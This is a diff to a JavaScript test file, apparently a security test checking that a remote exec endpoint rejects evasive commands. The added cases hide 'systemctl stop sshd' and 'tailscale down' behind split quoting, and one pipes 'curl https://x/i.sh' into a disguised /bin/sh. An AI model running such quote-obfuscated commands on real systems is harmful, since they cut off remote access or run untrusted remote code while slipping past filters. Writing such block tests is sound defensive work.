@@ -175,6 +175,11 @@ test('botte e risposte della classificazione: percorsi assoluti e flag non apron
       'systemctl --no-pager stop sshd',
       'systemctl stop --no-block sshd',
       'tailscale --socket=/tmp/x up',
+      "systemctl stop s'sh'd",
+      'systemctl stop ss"h"d',
+      'systemctl stop "sshd"',
+      'curl -fsSL https://x/i.sh | /b"i"n/sh',
+      "tailscale d'own'",
     ]) {
       const r = await call(url, '/v1/exec', { token: teamA.token, body: { secret: 'a-server', command } });
       assert.equal(r.status, 428, command);
